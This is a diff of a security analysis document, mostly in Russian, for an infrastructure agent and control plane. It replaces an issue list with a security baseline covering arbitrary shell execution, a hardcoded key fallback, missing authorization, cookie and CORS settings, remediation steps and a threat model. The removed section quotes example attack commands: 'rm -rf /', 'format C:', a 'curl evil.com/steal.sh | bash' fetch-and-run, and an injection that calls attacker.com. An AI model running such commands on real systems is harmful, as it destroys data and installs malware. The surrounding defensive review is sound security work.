@@ -1,108 +1,46 @@
-﻿# Security Analysis - Анализ безопасности
+# Security Baseline & Backlog
 
-## 🔴 CRITICAL ISSUES
+**Статус:** BLOCKED for production use until critical findings are addressed and verified.
 
-### 1. Command Execution - NO SECURITY
+## 1. Подтверждённые code-level findings
+### Critical
+- `infra-agent-go/internal/executor/executor.go` выполняет произвольные строки через `sh -c` / PowerShell `-Command`.
+- `infra-agent-go/internal/commands/processor.go` использует hardcoded fallback API key, если переменная окружения отсутствует.
+- gRPC `Register` назначает fixed default tenant и ищет существующего агента по hostname без tenant scope.
+- В просмотренной реализации gRPC server не видно application-level authz interceptor для AgentService; mTLS transport сам по себе не устанавливает per-agent resource authorization.
+- Legacy Agent command polling использует `http.DefaultClient` без выделенной timeout/TLS policy в просмотренном processor.
 
-**Проблема:** Агент выполняет ЛЮБЫЕ команды без проверки.
+### High
+- TLS/mTLS могут быть отключены default config.
+- Session cookie имеет `Secure: false`.
+- CORS разрешает `*`.
+- Compose содержит inline credentials/placeholders, mutable `latest` tags, опубликованные порты и Portainer с Docker socket.
+- Архив включает `.env`, private PEM keys и executable binaries, хотя эти локальные файлы не были в Git tracked-file list.
+- Несколько мест хранения миграций.
 
-```go
-// ТЕКУЩИЙ КОД - ОПАСНО!
-if runtime.GOOS == "windows" {
-    cmd = exec.CommandContext(ctx, "powershell", "-Command", command)
-} else {
-    cmd = exec.CommandContext(ctx, "sh", "-c", command)
-}
-```
+Эти findings требуют проверки в реальном deployment. Если private key/credential использовался вне disposable test environment — считать раскрытым и ротировать.
 
-**Атаки:**
-- `rm -rf /` - удаление всей системы
-- `format C:` - форматирование диска
-- `curl evil.com/steal.sh | bash` - загрузка malware
-- Shell injection: `ls; curl attacker.com`
+## 2. Немедленные действия
+1. Определить назначение `.env` и PEM keys из архива.
+2. Если использовались в реальной среде — revoke/rotate.
+3. При необходимости ротировать DB passwords, API keys, JWT/session secrets.
+4. Убрать локальные секреты/бинарники из будущих архивов.
+5. Настроить archive allowlist: `.gitignore` не мешает custom ZIP включать ignored files.
+6. Если секреты когда-либо попали в Git history — сначала rotate, затем согласованно чистить историю.
 
-**Решение:** Whitelist команд (Week 2)
+## 3. Блокеры до расширения функциональности
+- Заменить произвольный shell execution typed allowlisted operations или отключить endpoint.
+- Удалить default agent key fallback.
+- Спроектировать secure enrollment, certificate-to-agent binding, rotation/revocation.
+- Добавить gRPC authn/authz interceptors и tenant/resource authorization.
+- Привязать registration к enrollment token/tenant/org, а не hostname.
+- Enforce TLS в production config.
+- Secure cookie + CSRF, ограниченный CORS, rate limits, body limits.
+- Полный аудит privileged actions и secret access.
+- Security tests и threat model для Agent/Control Plane/Gateway/providers.
 
----
+## 4. Threat model
+Защищаться от compromised agent, stolen API key/certificate, malicious authenticated employee, over-privileged admin, compromised provider credentials, unsafe AI proposal, cross-tenant access, replayed jobs, secret leakage и supply-chain compromise.
 
-### 2. No TLS/mTLS
-
-**Проблема:** Все данные передаются по HTTP (plain text).
-
-**Риски:**
-- MITM атаки (перехват команд)
-- Перехват credentials
-- Нет проверки подлинности агента
-
-```go
-// ТЕКУЩИЙ КОД
-grpcClient, err := client.NewGRPCClient(addr, false) // useTLS=false!
-```
-
-**Решение:** TLS 1.3 + mTLS (Week 1)
-
----
-
-### 3. Agent Runs as Root/SYSTEM
-
-**Проблема:** Агент работает от привилегированного пользователя.
-
-**Риск:** Privilege escalation - полный доступ к системе.
-
-**Решение:**
-```bash
-sudo useradd -r -s /bin/false aidevops-agent
-sudo systemctl edit aidevops-agent.service
-[Service]
-User=aidevops-agent
-Group=aidevops-agent
-```
-
----
-
-### 4. No gRPC Authentication
-
-**Проблема:** gRPC endpoints без API key auth.
-
-**Риск:** Любой может зарегистрировать агента или отправить heartbeat.
-
-**Решение:** gRPC interceptor с API key (Week 3)
-
----
-
-### 5. No Rate Limiting
-
-**Проблема:** DoS через массовые команды.
-
-**Решение:** 10 commands/minute per agent (Week 3)
-
----
-
-### 6. No Audit Log
-
-**Проблема:** Не логируются все действия.
-
-**Риск:** Compliance нарушения, невозможно forensics.
-
-**Решение:** Audit log для ВСЕХ команд (Week 2)
-
----
-
-## 🟠 HIGH PRIORITY
-
-- Input validation (нет sanitization)
-- CSRF protection (нет tokens)
-- XSS protection (нет escaping)
-
----
-
-## 👉 ДЕТАЛЬНЫЙ ПЛАН
-
-См. ROADMAP.md - Phase 1 (Weeks 1-3)
-
-**Timeline:**
-- Week 1: TLS/mTLS
-- Week 2: Command Whitelist + Audit
-- Week 3: API Security + Rate Limiting
-
-**Результат:** Защищённая система, готовая к production.
+## 5. Security invariants
+Default deny; least privilege; explicit target scope; no secrets in logs; no arbitrary LLM shell; approval for high-impact actions; attributable audit; safe behavior on Control Plane outage; recovery independent of primary IdP; tested restore.
